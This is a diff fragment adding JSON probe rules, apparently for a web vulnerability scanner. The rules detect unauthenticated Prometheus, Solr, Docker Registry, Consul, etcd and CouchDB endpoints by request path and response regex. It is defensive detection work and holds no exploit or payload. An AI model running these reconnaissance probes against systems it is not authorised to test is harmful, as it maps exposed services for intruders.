+        "name": "Prometheus Metrics Exposed",
+        "path": "/metrics",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)text/plain",
+        "bodyRegex": "(?s)(?=.*# HELP)(?=.*# TYPE)",
+        "otherInfo": "Prometheus metrics endpoint is exposed. Label values are not included in this alert.",
+        "minStrength": 1
+      },
+      {
+        "ref": "actuator-prometheus",
+        "name": "Prometheus Metrics Exposed",
+        "path": "/actuator/prometheus",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)text/plain",
+        "bodyRegex": "(?s)(?=.*# HELP)(?=.*# TYPE)",
+        "otherInfo": "Prometheus metrics endpoint is exposed via Actuator.",
+        "minStrength": 1
+      }
+    ]
+  },
+  "60561": {
+    "key": "solr",
+    "risk": "medium",
+    "confidence": "high",
+    "cwe": 306,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "solr-system",
+        "name": "Apache Solr Admin Info Exposed",
+        "path": "/solr/admin/info/system",
+        "query": "wt=json",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*lucene)(?=.*solr-spec-version)",
+        "otherInfo": "The Solr admin system info endpoint is readable without authentication."
+      },
+      {
+        "ref": "solr-cores",
+        "name": "Apache Solr Core Status Exposed",
+        "path": "/solr/admin/cores",
+        "query": "wt=json",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*\"status\")(?=.*\"responseHeader\")",
+        "otherInfo": "Solr core status is readable without authentication. Core names are not included."
+      }
+    ]
+  },
+  "60563": {
+    "key": "nginxsurface",
+    "risk": "info",
+    "confidence": "medium",
+    "cwe": 200,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "nginx-detected",
+        "name": "nginx Feature Surface (version not verifiable)",
+        "path": "/",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)server:\\s*nginx",
+        "otherInfo": "nginx is present but the version was not verified from this header. Review HTTP/2/HTTP/3, mail proxy, SSI/mirror, mp4 and rewrite/alias configuration and patch level manually; no crash/UAF trigger was sent.",
+        "minStrength": 1
+      }
+    ]
+  },
+  "60567": {
+    "key": "internalservices",
+    "risk": "medium",
+    "confidence": "high",
+    "cwe": 306,
+    "wasc": 13,
+    "category": "info",
+    "tags": [
+      "OWASP_2025_A06"
+    ],
+    "probes": [
+      {
+        "ref": "docker-registry",
+        "name": "Docker Registry v2 Exposure",
+        "path": "/v2/",
+        "status": [
+          200,
+          401
+        ],
+        "headerRegex": "(?i)Docker-Distribution-Api-Version:\\s*registry/2\\.0",
+        "otherInfo": "A Docker Registry v2 API is exposed."
+      },
+      {
+        "ref": "docker-registry-catalog",
+        "name": "Docker Registry Anonymous Catalog Access",
+        "path": "/v2/_catalog",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*\"repositories\")(?=.*\\[)",
+        "otherInfo": "The registry catalog is readable anonymously. Repository names are not included."
+      },
+      {
+        "ref": "consul",
+        "name": "Consul Agent API Exposed",
+        "path": "/v1/agent/self",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*Config)(?=.*Member)",
+        "otherInfo": "HashiCorp Consul agent API is readable without authentication."
+      },
+      {
+        "ref": "etcd",
+        "name": "etcd Version API Exposed",
+        "path": "/version",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?s)(?=.*etcdserver)(?=.*etcdcluster)",
+        "otherInfo": "etcd version endpoint is exposed without authentication."
+      },
+      {
+        "ref": "couchdb",
+        "name": "CouchDB Welcome API Exposed",
+        "path": "/",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "(?i)\"couchdb\"\\s*:\\s*\"Welcome\"",
+        "otherInfo": "Apache CouchDB is exposed without authentication."
+      },
+      {
+        "ref": "couchdb-all-dbs",
+        "name": "CouchDB Anonymous Database Listing",
+        "path": "/_all_dbs",
+        "status": [
+          200
+        ],
+        "headerRegex": "(?i)application/json",
+        "bodyRegex": "^\\s*\\[",
+        "otherInfo": "CouchDB lists databases without authentication. Database names are not included."
+      }
+    ]
+  }
+}
